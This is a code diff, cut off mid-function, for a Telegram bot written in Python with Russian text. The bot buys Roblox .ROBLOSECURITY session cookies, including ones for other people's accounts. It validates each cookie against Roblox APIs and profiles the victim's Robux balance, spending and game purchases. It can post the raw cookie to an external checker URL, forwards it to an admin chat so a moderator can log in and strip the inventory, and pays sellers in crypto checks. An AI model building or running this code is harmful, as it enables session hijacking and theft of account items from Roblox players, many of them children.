@@ -1,14 +1,15 @@
 import asyncio
 import html
+import io
 import os
 import re
-from typing import Optional, Tuple
+from typing import Dict, List, Optional, Tuple
 
 import aiohttp
 from aiogram import Bot, Dispatcher, F, Router
 from aiogram.client.default import DefaultBotProperties
 from aiogram.enums import ParseMode
-from aiogram.filters import Command, CommandStart
+from aiogram.filters import CommandStart
 from aiogram.fsm.context import FSMContext
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.types import (
@@ -21,10 +22,38 @@ from aiogram.types import (
 
 # ================= НАСТРОЙКИ =================
 BOT_TOKEN = os.getenv("BOT_TOKEN", "ВСТАВЬ_СЮДА_ТОКЕН_БОТА")
-# ID чата/группы, куда будут приходить заявки с куками (например: -1001234567890 или твой личный Telegram ID)
 ADMIN_CHAT_ID = int(os.getenv("ADMIN_CHAT_ID", "123456789"))
 
+MAX_COOKIES_PER_BATCH = int(os.getenv("MAX_COOKIES_PER_BATCH", "10"))
+MIN_LOOT_USD = float(os.getenv("MIN_LOOT_USD", "10.0"))
+# Опционально: URL внешнего парсера инвентаря (POST {cookie, game, user_id} -> {usd, summary})
+STARPETS_CHECKER_API = os.getenv("STARPETS_CHECKER_API", "").strip()
+
+# Токены для автосоздания чеков по команде "@send 1 usdt" / "@xrocket 1 usdt"
+CRYPTO_PAY_TOKEN = os.getenv("CRYPTO_PAY_TOKEN", "").strip()
+XROCKET_API_KEY = os.getenv("XROCKET_API_KEY", "").strip()
+
 COOKIE_PREFIX = "_|WARNING:-DO-NOT-SHARE-THIS.--"
+MAX_TXT_SIZE_BYTES = 5 * 1024 * 1024  # 5 МБ
+
+GAME_PLACES = {
+    "Adopt Me": {"place_id": 920587237, "aliases": ["adopt me"]},
+    "MM2": {"place_id": 142823291, "aliases": ["murder mystery 2", "mm2"]},
+}
+
+ASSET_ALIASES = {
+    "UDST": "USDT",
+    "USTD": "USDT",
+    "USDT": "USDT",
+    "TON": "TON",
+    "TONCOIN": "TON",
+    "BTC": "BTC",
+    "ETH": "ETH",
+    "LTC": "LTC",
+    "TRX": "TRX",
+    "BNB": "BNB",
+    "USDC": "USDC",
+}
 # =============================================
 
 bot = Bot(token=BOT_TOKEN, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
@@ -33,25 +62,27 @@ router = Router()
 dp.include_router(router)
 
 order_counter = 0
+active_orders: Dict[int, dict] = {}
+universe_cache: Dict[int, Optional[int]] = {}
 
 
 class SellStates(StatesGroup):
     waiting_cookie = State()
     choosing_game = State()
     choosing_owner = State()
-    confirming_foreign = State()
+    confirming_submit = State()
 
 
 class AdminPayStates(StatesGroup):
-    waiting_check_link = State()
+    waiting_check = State()
 
 
 # ================= КЛАВИАТУРЫ =================
 def main_menu_kb() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(
         inline_keyboard=[
-            [InlineKeyboardButton(text="💸 Сдать кук (-25% от StarPets)", callback_data="start_sell")],
-            [InlineKeyboardButton(text="ℹ️ Условия и скорость выплаты", callback_data="info")],
+            [InlineKeyboardButton(text="💸 Сдать куки (-25% от StarPets)", callback_data="start_sell")],
+            [InlineKeyboardButton(text="ℹ️ Условия и лимиты", callback_data="info")],
         ]
     )
 
@@ -86,10 +117,15 @@ def owner_choice_kb() -> InlineKeyboardMarkup:
     )
 
 
-def foreign_confirm_kb() -> InlineKeyboardMarkup:
+def submit_confirm_kb() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(
         inline_keyboard=[
-            [InlineKeyboardButton(text="✅ Понятно, отправить заявку", callback_data="confirm_foreign")],
+            [
+                InlineKeyboardButton(
+                    text=f"✅ Подтверждаю: лута от ${MIN_LOOT_USD:.0f}+",
+                    callback_data="confirm_submit",
+                )
+            ],
             [InlineKeyboardButton(text="« Назад", callback_data="back_to_owner")],
             [InlineKeyboardButton(text="❌ Отмена", callback_data="cancel")],
         ]
@@ -119,55 +155,332 @@ def admin_order_kb(user_id: int, order_id: int) -> InlineKeyboardMarkup:
     )
 
 
-# ================= ПРОВЕРКА КУКА ROBLOX =================
-def extract_roblox_cookie(text: str) -> Optional[str]:
+def admin_cancel_pay_kb(order_id: int) -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup(
+        inline_keyboard=[
+            [InlineKeyboardButton(text="❌ Отмена выдачи чека", callback_data=f"admin_pay_cancel:{order_id}")]
+        ]
+    )
+
+
+# ================= ИЗВЛЕЧЕНИЕ КУКОВ =================
+def extract_all_roblox_cookies(text: str) -> List[str]:
     if not text:
-        return None
-    cleaned = text.strip()
-    idx = cleaned.find(COOKIE_PREFIX)
-    if idx == -1:
-        return None
-    cookie = cleaned[idx:].split()[0].strip()
-    if len(cookie) < 100:
-        return None
-    return cookie
+        return []
+    found: List[str] = []
+    seen = set()
+
+    for line in text.replace("\x00", "").splitlines():
+        cleaned = line.strip()
+        if not cleaned:
+            continue
+        idx = cleaned.find(COOKIE_PREFIX)
+        if idx == -1:
+            continue
+        candidate = re.split(r'[\s"\'<>]+', cleaned[idx:])[0].strip()
+        if len(candidate) >= 100 and candidate not in seen:
+            seen.add(candidate)
+            found.append(candidate)
+
+    return found
 
 
-async def check_roblox_cookie(cookie: str) -> Tuple[bool, dict]:
+# ================= ПРОВЕРКА КУКА И СТАТИСТИКИ ROBLOX =================
+async def get_universe_id(session: aiohttp.ClientSession, place_id: int) -> Optional[int]:
+    if place_id in universe_cache:
+        return universe_cache[place_id]
+    try:
+        async with session.get(f"https://apis.roblox.com/universes/v1/places/{place_id}/universe") as resp:
+            if resp.status == 200:
+                data = await resp.json()
+                uid = data.get("universeId")
+                universe_cache[place_id] = int(uid) if uid else None
+                return universe_cache[place_id]
+    except Exception:
+        pass
+    universe_cache[place_id] = None
+    return None
+
+
+async def fetch_robux(session: aiohttp.ClientSession, user_id: int) -> int:
+    try:
+        async with session.get(f"https://economy.roblox.com/v1/users/{user_id}/currency") as resp:
+            if resp.status == 200:
+                data = await resp.json()
+                return int(data.get("robux", 0))
+    except Exception:
+        pass
+    return 0
+
+
+async def fetch_yearly_purchases(session: aiohttp.ClientSession, user_id: int) -> int:
+    try:
+        url = (
+            f"https://economy.roblox.com/v2/users/{user_id}/transaction-totals"
+            "?timeFrame=Year&transactionType=summary"
+        )
+        async with session.get(url) as resp:
+            if resp.status == 200:
+                data = await resp.json()
+                return abs(int(data.get("purchasesTotal") or 0))
+    except Exception:
+        pass
+    return 0
+
+
+async def fetch_game_donate(
+    session: aiohttp.ClientSession,
+    user_id: int,
+    place_id: int,
+    universe_id: Optional[int],
+    aliases: List[str],
+) -> int:
+    total = 0
+    cursor = ""
+    for _ in range(2):
+        url = (
+            f"https://economy.roblox.com/v2/users/{user_id}/transactions"
+            f"?transactionType=Purchase&limit=100"
+            + (f"&cursor={cursor}" if cursor else "")
+        )
+        try:
+            async with session.get(url) as resp:
+                if resp.status != 200:
+                    break
+                tx_json = await resp.json()
+        except Exception:
+            break
+
+        for tx in tx_json.get("data", []):
+            amount = abs(int((tx.get("currency") or {}).get("amount") or 0))
+            if not amount:
+                continue
+            details = tx.get("details") or {}
+            place_info = details.get("place") or {}
+            tx_place_id = int(place_info.get("placeId") or 0)
+            tx_universe_id = int(place_info.get("universeId") or 0)
+            desc = f"{tx.get('description', '')} {details.get('name', '')}".lower()
+
+            if (
+                tx_place_id == place_id
+                or (universe_id and tx_universe_id == universe_id)
+                or any(alias in desc for alias in aliases)
+            ):
+                total += amount
+
+        cursor = tx_json.get("nextPageCursor") or ""
+        if not cursor:
+            break
+    return total
+
+
+async def fetch_game_badges_count(
+    session: aiohttp.ClientSession,
+    user_id: int,
+    place_id: int,
+    universe_id: Optional[int],
+) -> int:
+    count = 0
+    cursor = ""
+    for _ in range(2):
+        url = (
+            f"https://badges.roblox.com/v1/users/{user_id}/badges"
+            f"?limit=100&sortOrder=Desc"
+            + (f"&cursor={cursor}" if cursor else "")
+        )
+        try:
+            async with session.get(url) as resp:
+                if resp.status != 200:
+                    break
+                b_json = await resp.json()
+        except Exception:
+            break
+
+        for badge in b_json.get("data", []):
+            awarder_id = int((badge.get("awarder") or {}).get("id") or 0)
+            if awarder_id == place_id or (universe_id and awarder_id == universe_id):
+                count += 1
+
+        cursor = b_json.get("nextPageCursor") or ""
+        if not cursor:
+            break
+    return count
+
+
+async def check_roblox_cookie(cookie: str, game: str) -> Tuple[bool, dict, str]:
     """
-    Проверяет валидность .ROBLOSECURITY и получает ник, ID и баланс Robux.
+    Проверяет валидность .ROBLOSECURITY и собирает статистику по профилю и выбранной игре.
+    Если задан STARPETS_CHECKER_API, дополнительно отсекает куки ниже MIN_LOOT_USD.
     """
     headers = {
         "Cookie": f".ROBLOSECURITY={cookie}",
         "User-Agent": "Mozilla/5.0",
     }
-    timeout = aiohttp.ClientTimeout(total=10)
+    timeout = aiohttp.ClientTimeout(total=15)
+
     try:
         async with aiohttp.ClientSession(headers=headers, timeout=timeout) as session:
             async with session.get("https://users.roblox.com/v1/users/authenticated") as resp:
                 if resp.status != 200:
-                    return False, {}
+                    return False, {}, "Невалидный кук или устаревшая сессия"
                 user_data = await resp.json()
 
             user_id = user_data.get("id")
             username = user_data.get("name", "Unknown")
-            display_name = user_data.get("displayName", username)
+            if not user_id:
+                return False, {}, "Не удалось получить профиль Roblox"
 
-            robux = 0
-            if user_id:
-                async with session.get(f"https://economy.roblox.com/v1/users/{user_id}/currency") as cur_resp:
-                    if cur_resp.status == 200:
-                        cur_data = await cur_resp.json()
-                        robux = cur_data.get("robux", 0)
+            game_cfg = GAME_PLACES.get(game, {"place_id": 0, "aliases": []})
+            place_id = game_cfg["place_id"]
+            aliases = game_cfg["aliases"]
+            universe_id = await get_universe_id(session, place_id) if place_id else None
 
-            return True, {
+            robux, yearly_spend, game_donate, game_badges = await asyncio.gather(
+                fetch_robux(session, user_id),
+                fetch_yearly_purchases(session, user_id),
+                fetch_game_donate(session, user_id, place_id, universe_id, aliases),
+                fetch_game_badges_count(session, user_id, place_id, universe_id),
+            )
+
+            ext_usd: Optional[float] = None
+            ext_summary = ""
+            if STARPETS_CHECKER_API:
+                try:
+                    async with session.post(
+                        STARPETS_CHECKER_API,
+                        json={"cookie": cookie, "game": game, "user_id": user_id},
+                        headers={"Content-Type": "application/json"},
+                    ) as ext_resp:
+                        if ext_resp.status == 200:
+                            ext_data = await ext_resp.json()
+                            ext_usd = float(ext_data.get("usd", 0.0))
+                            ext_summary = str(ext_data.get("summary", ""))
+                except Exception:
+                    pass
+
+            profile = {
                 "user_id": user_id,
                 "username": username,
-                "display_name": display_name,
                 "robux": robux,
+                "yearly_spend": yearly_spend,
+                "game_donate": game_donate,
+                "game_badges": game_badges,
+                "ext_usd": ext_usd,
+                "ext_summary": ext_summary,
             }
+
+            if ext_usd is not None and ext_usd < MIN_LOOT_USD:
+                return (
+                    False,
+                    profile,
+                    f"Лут оценён в ${ext_usd:.2f} (минимум ${MIN_LOOT_USD:.2f} по StarPets)",
+                )
+
+            return True, profile, ""
     except Exception:
-        return False, {}
+        return False, {}, "Ошибка подключения к API Roblox"
+
+
+# ================= СОЗДАНИЕ / ПАРСИНГ ЧЕКОВ =================
+def parse_moderator_check_command(text: str) -> Optional[Tuple[str, str, str]]:
+    """
+    Строгий формат: @send 1 usdt / @send 1.5 udst / @xrocket 2 ton
+    """
+    if not text:
+        return None
+    match = re.fullmatch(
+        r"@(send|cryptobot|xrocket)\s+(\d+(?:[.,]\d+)?)\s+([a-zA-Z]{2,10})",
+        text.strip(),
+        flags=re.IGNORECASE,
+    )
+    if not match:
+        return None
+
+    cmd = match.group(1).lower()
+    amount_str = match.group(2).replace(",", ".")
+    raw_asset = match.group(3).upper()
+
+    try:
+        if float(amount_str) <= 0:
+            return None
+    except ValueError:
+        return None
+
+    asset = ASSET_ALIASES.get(raw_asset, raw_asset)
+    provider = "xRocket" if cmd == "xrocket" else "CryptoBot"
+    return provider, amount_str, asset
+
+
+def extract_inline_check_url(message: Message, expected_provider: str) -> Optional[str]:
+    if not message.reply_markup or not message.reply_markup.inline_keyboard:
+        return None
+    for row in message.reply_markup.inline_keyboard:
+        for btn in row:
+            url = (btn.url or "").strip()
+            if not url:
+                continue
+            low = url.lower()
+            if expected_provider == "CryptoBot" and ("t.me/send?" in low or "t.me/cryptobot?" in low):
+                return url
+            if expected_provider == "xRocket" and ("t.me/xrocket?" in low or "t.me/tonrocketbot?" in low):
+                return url
+    return None
+
+
+async def create_cryptobot_check(amount_str: str, asset: str, pin_user_id: int) -> Tuple[Optional[str], str]:
+    if not CRYPTO_PAY_TOKEN:
+        return (
+            None,
+            "Не задан CRYPTO_PAY_TOKEN в переменных окружения Bothost. "
+            "Добавьте токен из @CryptoBot (Crypto Pay → My Apps) или выберите всплывающий инлайн-чек после ввода @send.",
+        )
+    url = "https://pay.crypt.bot/api/createCheck"
+    headers = {"Crypto-Pay-API-Token": CRYPTO_PAY_TOKEN}
+    payload = {
+        "asset": asset,
+        "amount": amount_str,
+        "pin_to_user_id": pin_user_id,
+    }
+    try:
+        async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=12)) as session:
+            async with session.post(url, headers=headers, json=payload) as resp:
+                data = await resp.json()
+                if data.get("ok") and data.get("result", {}).get("bot_check_url"):
+                    return data["result"]["bot_check_url"], ""
+                err = (data.get("error") or {}).get("name") or str(data)
+                return None, f"Crypto Bot API ошибка: {err}"
+    except Exception as exc:
+        return None, f"Ошибка запроса к Crypto Bot API: {exc}"
+
+
+async def create_xrocket_check(amount_str: str, asset: str) -> Tuple[Optional[str], str]:
+    if not XROCKET_API_KEY:
+        return (
+            None,
+            "Не задан XROCKET_API_KEY в переменных окружения Bothost. "
+            "Добавьте ключ из @xrocket (Rocket Pay) или выберите всплывающий инлайн-чек после ввода @xrocket.",
+        )
+    currency = "TONCOIN" if asset == "TON" else asset
+    url = "https://pay.xrocket.tg/multi-cheque"
+    headers = {"Rocket-Pay-Key": XROCKET_API_KEY}
+    payload = {
+        "currency": currency,
+        "chequePerUser": float(amount_str),
+        "usersNumber": 1,
+        "refProgram": 0,
+        "sendNotifications": True,
+        "enableCaptcha": False,
+    }
+    try:
+        async with aiohttp.ClientSession(timeout=aiohttp.ClientTimeout(total=12)) as session:
+            async with session.post(url, headers=headers, json=payload) as resp:
+                data = await resp.json()
+                link = (data.get("data") or {}).get("link")
+                if data.get("success") and link:
+                    return link, ""
+                return None, f"xRocket API ошибка: {data.get('message') or data}"
+    except Exception as exc:
+        return None, f"Ошибка запроса к xRocket API: {exc}"
 
 
 # ================= ХЭНДЛЕРЫ ПОЛЬЗОВАТЕЛЯ =================
@@ -176,13 +489,12 @@ async def cmd_start(message: Message, state: FSMContext):
     await state.clear()
     welcome_text = (
         "👋 <b>Добро пожаловать в бота по скупке Adopt Me и MM2!</b>\n\n"
-        "📉 <b>Курс скупки:</b> <code>-25%</code> от актуальной цены на сайте <b>StarPets</b>.\n"
+        "📉 <b>Курс скупки:</b> <code>-25%</code> от цены на сайте <b>StarPets</b>.\n"
+        f"💰 <b>Минимальная сумма лута:</b> на каждом аккаунте должно быть лута <b>больше чем на ${MIN_LOOT_USD:.0f}</b> по StarPets (пустые и дешёвые куки отклоняются).\n"
+        f"📄 <b>Лимит загрузки:</b> можно отправить один кук текстом или <b>.TXT файл</b> — максимум <b>{MAX_COOKIES_PER_BATCH} куков</b> в одном файле.\n\n"
         "⚡ <b>Моментальная выплата:</b> после передачи куки вы получаете свои деньги "
-        "<b>сразу после подсчёта модерацией</b> — вам <b>не нужно ждать</b>, пока предметы "
-        "продадутся на сайте StarPets!\n\n"
-        "💳 Выплачиваем чеками <b>Crypto Bot</b> или <b>xRocket</b> прямо в этого бота.\n\n"
-        "Нажмите кнопку ниже или просто отправьте ваш кук Roblox в формате:\n"
-        "<code>_|WARNING:-DO-NOT-SHARE-THIS.--...</code>"
+        "<b>сразу после подсчёта модерацией</b> — ждать продажи на сайте StarPets <b>не нужно</b>!\n"
+        "💳 Выплаты приходят чеком <b>Crypto Bot</b> или <b>xRocket</b> прямо сюда."
     )
     await message.answer(welcome_text, reply_markup=main_menu_kb())
 
@@ -190,12 +502,12 @@ async def cmd_start(message: Message, state: FSMContext):
 @router.callback_query(F.data == "info")
 async def cb_info(callback: CallbackQuery):
     text = (
-        "📌 <b>Как проходит сделка:</b>\n\n"
-        "1️⃣ Вы отправляете кук Roblox (<code>_|WARNING:-DO-NOT-SHARE-THIS.--...</code>).\n"
-        "2️⃣ Выбираете игру (<b>Adopt Me</b> или <b>MM2</b>) и тип аккаунта.\n"
-        "3️⃣ Модератор заходит, оценивает инвентарь по прайсу <b>StarPets -25%</b> и забирает лут.\n"
-        "4️⃣ Сразу после подсчёта модерацией вам в бота приходит чек <b>Crypto Bot</b> или <b>xRocket</b>.\n\n"
-        "⏳ <b>Ждать продажи вещей на StarPets не нужно</b> — выплата происходит сразу после проверки!"
+        "📌 <b>Условия и порядок скупки:</b>\n\n"
+        f"1️⃣ Отправляете кук текстом или <b>.TXT файл</b> (максимум <b>{MAX_COOKIES_PER_BATCH} куков</b> в одном файле).\n"
+        f"2️⃣ <b>Важно:</b> на каждом отправленном аккаунте должно быть лута <b>больше чем на ${MIN_LOOT_USD:.0f}</b> по ценам StarPets. Аккаунты с лутом меньше ${MIN_LOOT_USD:.0f} не скупаются и отклоняются.\n"
+        "3️⃣ Выбираете игру (<b>Adopt Me</b> или <b>MM2</b>) и тип аккаунта.\n"
+        "4️⃣ Модерация проверяет инвентарь, считает сумму по <b>StarPets -25%</b> и сразу отправляет чек <b>Crypto Bot</b> или <b>xRocket</b>.\n\n"
+        "⏳ <b>Ждать продажи вещей на StarPets не нужно</b> — выплата сразу после подсчёта!"
     )
     await callback.message.edit_text(text, reply_markup=main_menu_kb())
     await callback.answer()
@@ -212,66 +524,106 @@ async def cb_cancel(callback: CallbackQuery, state: FSMContext):
 async def cb_start_sell(callback: CallbackQuery, state: FSMContext):
     await state.set_state(SellStates.waiting_cookie)
     await callback.message.edit_text(
-        "🔑 <b>Отправьте ваш кук Roblox</b> одним сообщением.\n\n"
-        "Формат:\n"
-        "<code>_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|...</code>\n\n"
-        "⚡ Напоминаем: после передачи куки вы получите деньги <b>сразу после подсчёта модерацией</b> — "
-        "ждать продажи на сайте StarPets не нужно.",
+        f"🔑 <b>Отправьте кук текстом или прикрепите .TXT файл (максимум {MAX_COOKIES_PER_BATCH} куков в одном файле).</b>\n\n"
+        f"⚠️ <b>ОБЯЗАТЕЛЬНОЕ УСЛОВИЕ:</b>\n"
+        f"На каждом куке должно быть лута <b>больше чем на ${MIN_LOOT_USD:.0f}</b> по ценам <b>StarPets</b>! "
+        f"Не отправляйте пустые аккаунты или инвентари дешевле ${MIN_LOOT_USD:.0f} — они будут отклонены.\n\n"
+        "Формат кука:\n"
+        "<code>_|WARNING:-DO-NOT-SHARE-THIS.--...</code>\n\n"
+        "⚡ Деньги выплачиваются <b>сразу после подсчёта модерацией</b> — ждать продажи на StarPets не нужно.",
         reply_markup=cancel_kb(),
     )
     await callback.answer()
 
 
-@router.message(SellStates.waiting_cookie)
-async def process_cookie_in_state(message: Message, state: FSMContext):
-    await handle_cookie_submission(message, state)
+async def receive_cookies_batch(message: Message, state: FSMContext, cookies: List[str]):
+    if not cookies:
+        await message.answer(
+            "⚠️ Не найдено ни одного кука в формате:\n"
+            "<code>_|WARNING:-DO-NOT-SHARE-THIS.--...</code>",
+            reply_markup=cancel_kb(),
+        )
+        return
+
+    if len(cookies) > MAX_COOKIES_PER_BATCH:
+        await message.answer(
+            f"🚫 <b>Превышен лимит куков!</b>\n\n"
+            f"В вашем сообщении/файле найдено: <b>{len(cookies)} куков</b>.\n"
+            f"За один раз можно загрузить <b>максимум {MAX_COOKIES_PER_BATCH} куков</b> в одном .TXT файле.\n\n"
+            f"Оставьте до {MAX_COOKIES_PER_BATCH} куков (на каждом лута <b>от ${MIN_LOOT_USD:.0f}+</b> по StarPets) и отправьте файл снова.",
+            reply_markup=cancel_kb(),
+        )
+        return
+
+    await state.update_data(cookies=cookies)
+    await state.set_state(SellStates.choosing_game)
+    await message.answer(
+        f"📥 Загружено куков: <b>{len(cookies)} из {MAX_COOKIES_PER_BATCH}</b>\n"
+        f"💰 Напоминание: на каждом куке должно быть лута <b>больше ${MIN_LOOT_USD:.0f}</b> по StarPets.\n\n"
+        "🎮 <b>Выберите игру для скупки (-25% от StarPets):</b>",
+        reply_markup=game_choice_kb(),
+    )
 
 
-@router.message(F.text.contains(COOKIE_PREFIX))
-async def process_direct_cookie(message: Message, state: FSMContext):
+@router.message(F.document)
+async def handle_txt_document(message: Message, state: FSMContext):
+    if message.chat.id == ADMIN_CHAT_ID:
+        return
     current_state = await state.get_state()
     if current_state and current_state.startswith("AdminPayStates"):
         return
-    await handle_cookie_submission(message, state)
 
+    doc = message.document
+    filename = (doc.file_name or "").lower()
+    mime = (doc.mime_type or "").lower()
 
-async def handle_cookie_submission(message: Message, state: FSMContext):
-    cookie = extract_roblox_cookie(message.text or "")
-    if not cookie:
-        await message.answer(
-            "⚠️ Неверный формат кука.\n"
-            "Кук должен начинаться с:\n"
-            "<code>_|WARNING:-DO-NOT-SHARE-THIS.--Sharing-this-will-allow-someone-to-log-in-as-you-and-to-steal-your-ROBUX-and-items.|</code>",
-            reply_markup=cancel_kb(),
-        )
+    if not (filename.endswith(".txt") or mime == "text/plain"):
+        if current_state == SellStates.waiting_cookie.state:
+            await message.answer(
+                f"⚠️ Отправьте именно текстовый файл <b>.txt</b> (максимум {MAX_COOKIES_PER_BATCH} куков).",
+                reply_markup=cancel_kb(),
+            )
         return
 
-    wait_msg = await message.answer("⏳ Проверяю валидность кука...")
-    is_valid, profile = await check_roblox_cookie(cookie)
-
-    if not is_valid:
-        await wait_msg.edit_text(
-            "❌ <b>Кук невалидный или сессия устарела.</b>\n"
-            "Проверьте правильность копирования и отправьте рабочий кук:",
-            reply_markup=cancel_kb(),
-        )
+    if doc.file_size and doc.file_size > MAX_TXT_SIZE_BYTES:
+        await message.answer("⚠️ Файл слишком большой (максимум 5 МБ).", reply_markup=cancel_kb())
         return
 
-    await state.update_data(cookie=cookie, profile=profile)
-    await state.set_state(SellStates.choosing_game)
+    buf = io.BytesIO()
+    await bot.download(doc, destination=buf)
+    raw_bytes = buf.getvalue()
 
-    await wait_msg.edit_text(
-        f"✅ Кук принят! Аккаунт: <b>{html.escape(profile['username'])}</b> (Robux: <b>{profile['robux']}</b>)\n\n"
-        "🎮 <b>Выберите игру, с которой сдаёте лут (-25% от StarPets):</b>",
-        reply_markup=game_choice_kb(),
-    )
+    try:
+        text = raw_bytes.decode("utf-8")
+    except UnicodeDecodeError:
+        text = raw_bytes.decode("cp1251", errors="ignore")
+
+    cookies = extract_all_roblox_cookies(text)
+    await receive_cookies_batch(message, state, cookies)
+
+
+@router.message(SellStates.waiting_cookie, F.text)
+async def handle_cookie_text_in_state(message: Message, state: FSMContext):
+    cookies = extract_all_roblox_cookies(message.text or "")
+    await receive_cookies_batch(message, state, cookies)
+
+
+@router.message(F.text.contains(COOKIE_PREFIX))
+async def handle_direct_cookie_text(message: Message, state: FSMContext):
+    if message.chat.id == ADMIN_CHAT_ID:
+        return
+    current_state = await state.get_state()
+    if current_state and current_state.startswith("AdminPayStates"):
+        return
+    cookies = extract_all_roblox_cookies(message.text or "")
+    await receive_cookies_batch(message, state, cookies)
 
 
 @router.callback_query(F.data == "back_to_game")
 async def cb_back_to_game(callback: CallbackQuery, state: FSMContext):
     await state.set_state(SellStates.choosing_game)
     await callback.message.edit_text(
-        "🎮 <b>Выберите игру, с которой сдаёте лут (-25% от StarPets):</b>",
+        "🎮 <b>Выберите игру для скупки (-25% от StarPets):</b>",
         reply_markup=game_choice_kb(),
     )
     await callback.answer()
@@ -282,10 +634,9 @@ async def cb_game_chosen(callback: CallbackQuery, state: FSMContext):
     game = callback.data.split(":", 1)[1]
     await state.update_data(game=game)
     await state.set_state(SellStates.choosing_owner)
-
     await callback.message.edit_text(
         f"🎮 Игра: <b>{html.escape(game)}</b>\n\n"
-        "👥 <b>Укажите, чей это аккаунт:</b>",
+        "👥 <b>Укажите, чей это аккаунт (или чьи аккаунты в файле):</b>",
         reply_markup=owner_choice_kb(),
     )
     await callback.answer()
@@ -308,205 +659,337 @@ async def cb_back_to_owner(callback: CallbackQuery, state: FSMContext):
 async def cb_owner_chosen(callback: CallbackQuery, state: FSMContext):
     owner_type = callback.data.split(":", 1)[1]
     await state.update_data(owner_type=owner_type)
+    await state.set_state(SellStates.confirming_submit)
 
+    data = await state.get_data()
+    cookies_count = len(data.get("cookies") or [])
+    game = data.get("game", "Adopt Me")
+
+    foreign_block = ""
     if owner_type == "foreign":
-        await state.set_state(SellStates.confirming_foreign)
-        await callback.message.edit_text(
-            "⚠️ <b>ВНИМАНИЕ!</b>\n\n"
-            "Вы выбрали <b>чужой аккаунт</b>.\n"
-            "После того как лут с кука будет забран, <b>аккаунт будет термнут</b>.\n\n"
-            "Подтвердите отправку заявки модерации:",
-            reply_markup=foreign_confirm_kb(),
+        foreign_block = (
+            "🚨 <b>ПРЕДУПРЕЖДЕНИЕ ПО ЧУЖОМУ АККАУНТУ:</b>\n"
+            "После того как лут с кука будет забран, <b>аккаунт будет термнут</b>!\n\n"
         )
-        await callback.answer()
-        return
 
-    await finalize_and_send_to_admin(callback, state)
+    await callback.message.edit_text(
+        f"{foreign_block}"
+        f"💰 <b>ПОДТВЕРЖДЕНИЕ ТРЕБОВАНИЙ ПО ЛУТУ:</b>\n"
+        f"• Игра: <b>{html.escape(game)}</b>\n"
+        f"• Куков к отправке: <b>{cookies_count}</b>\n\n"
+        f"⚠️ Мы принимаем только аккаунты, на которых лута <b>БОЛЬШЕ ЧЕМ НА ${MIN_LOOT_USD:.0f}</b> по ценам <b>StarPets</b>.\n"
+        f"Если на куке меньше ${MIN_LOOT_USD:.0f} — заявка будет отклонена модерацией.\n\n"
+        "Нажмите кнопку ниже, чтобы подтвердить и отправить куки на проверку:",
+        reply_markup=submit_confirm_kb(),
+    )
+    await callback.answer()
 
 
-@router.callback_query(SellStates.confirming_foreign, F.data == "confirm_foreign")
-async def cb_confirm_foreign(callback: CallbackQuery, state: FSMContext):
-    await finalize_and_send_to_admin(callback, state)
+@router.callback_query(SellStates.confirming_submit, F.data == "confirm_submit")
+async def cb_confirm_submit(callback: CallbackQuery, state: FSMContext):
+    await process_batch_and_send(callback, state)
 
 
-async def finalize_and_send_to_admin(callback: CallbackQuery, state: FSMContext):
+async def process_batch_and_send(callback: CallbackQuery, state: FSMContext):
     global order_counter
     data = await state.get_data()
-    cookie: str = data.get("cookie", "")
-    game: str = data.get("game", "Не указана")
+    cookies: List[str] = data.get("cookies") or []
+    game: str = data.get("game", "Adopt Me")
     owner_type: str = data.get("owner_type", "own")
-    profile: dict = data.get("profile", {})
 
-    if not cookie:
-        await callback.message.edit_text("⚠️ Сессия истекла. Начните заново через /start.")
+    if not cookies:
+        await callback.message.edit_text(
+            "⚠️ Сессия истекла. Начните заново через /start.",
+            reply_markup=main_menu_kb(),
+        )
         await state.clear()
         await callback.answer()
         return
 
-    order_counter += 1
-    order_id = order_counter
+    await callback.answer("Проверяю куки...")
+    await callback.message.edit_text(
+        f"⏳ <b>Проверяю валидность куков ({len(cookies)} шт.)</b> для <b>{html.escape(game)}</b>..."
+    )
 
     user = callback.from_user
     tg_username = f"@{user.username}" if user.username else "без username"
     owner_label = "Свой аккаунт" if owner_type == "own" else "Чужой аккаунт (⚠️ БУДЕТ ТЕРМНУТ)"
 
-    rbx_name = html.escape(str(profile.get("username", "Unknown")))
-    rbx_id = html.escape(str(profile.get("user_id", "—")))
-    rbx_robux = profile.get("robux", 0)
+    accepted_lines: List[str] = []
+    rejected_lines: List[str] = []
 
-    admin_text = (
-        f"🔥 <b>НОВАЯ ЗАЯВКА НА СКУП #{order_id}</b>\n\n"
-        f"👤 <b>Продавец:</b> {html.escape(user.full_name)} ({tg_username})\n"
-        f"🆔 <b>TG ID:</b> <code>{user.id}</code>\n"
-        f"🎮 <b>Игра:</b> {html.escape(game)} (-25% от StarPets)\n"
-        f"📌 <b>Тип аккаунта:</b> {owner_label}\n\n"
-        f"🤖 <b>Roblox профиль:</b>\n"
-        f"• Ник: <b>{rbx_name}</b> (ID: <code>{rbx_id}</code>)\n"
-        f"• Баланс Robux: <b>{rbx_robux}</b>\n\n"
-        f"🍪 <b>Кук (нажмите чтобы скопировать):</b>\n"
-        f"<code>{html.escape(cookie)}</code>"
+    for idx, cookie in enumerate(cookies, start=1):
+        passed, profile, reject_reason = await check_roblox_cookie(cookie, game)
+
+        if not passed:
+            nick = profile.get("username") or f"Кук #{idx}"
+            rejected_lines.append(f"• <b>{html.escape(str(nick))}</b>: {html.escape(reject_reason)}")
+            continue
+
+        order_counter += 1
+        order_id = order_counter
+
+        rbx_name = html.escape(str(profile["username"]))
+        rbx_id = html.escape(str(profile["user_id"]))
+        rbx_robux = profile["robux"]
+        yearly_spend = profile["yearly_spend"]
+        game_donate = profile["game_donate"]
+        game_badges = profile["game_badges"]
+
+        ext_line = ""
+        if profile.get("ext_usd") is not None:
+            ext_line = (
+                f"• Оценка StarPets API: <b>${profile['ext_usd']:.2f}</b> "
+                f"({html.escape(profile.get('ext_summary') or '')})\n"
+            )
+
+        admin_text = (
+            f"🔥 <b>НОВАЯ ЗАЯВКА НА СКУП #{order_id}</b>\n\n"
+            f"👤 <b>Продавец:</b> {html.escape(user.full_name)} ({tg_username})\n"
+            f"🆔 <b>TG ID:</b> <code>{user.id}</code>\n"
+            f"🎮 <b>Игра:</b> {html.escape(game)} (-25% от StarPets)\n"
